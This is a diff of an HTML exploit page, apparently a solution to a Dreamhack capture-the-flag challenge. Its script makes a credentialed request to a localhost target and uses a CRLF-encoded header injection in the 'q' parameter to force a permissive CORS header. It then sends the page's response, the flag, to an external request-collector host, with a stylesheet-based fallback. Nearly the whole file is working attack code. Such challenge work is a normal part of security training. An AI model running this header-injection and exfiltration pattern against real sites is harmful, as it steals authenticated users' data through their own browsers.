@@ -1,5 +1,22 @@
-<html>
-<body>
-  <script>location.href="https://lpupecj.request.dreamhack.games"</script>
-</body>
-</html>
+  <!DOCTYPE html>
+  <html>
+  <head>
+    <link id="leak" rel="stylesheet" href="">
+  </head>
+  <body>
+  <script>
+    const ATTACKER = "https://lpupecj.request.dreamhack.games"; 
+    const TARGET = "http://localhost:3000/";
+    const flagUrl = TARGET + "?q=text%2Fplain%0d%0aAccess-Control-Allow-Origin%3A%20*";
+
+    fetch(flagUrl, { credentials: "include" })
+      .then(r => r.text())
+      .then(flag => {
+        fetch(ATTACKER + "?flag=" + encodeURIComponent(flag));
+      })
+      .catch(() => {
+        document.getElementById("leak").href = TARGET + "?q=text/css";
+      });
+  </script>
+  </body>
+  </html>
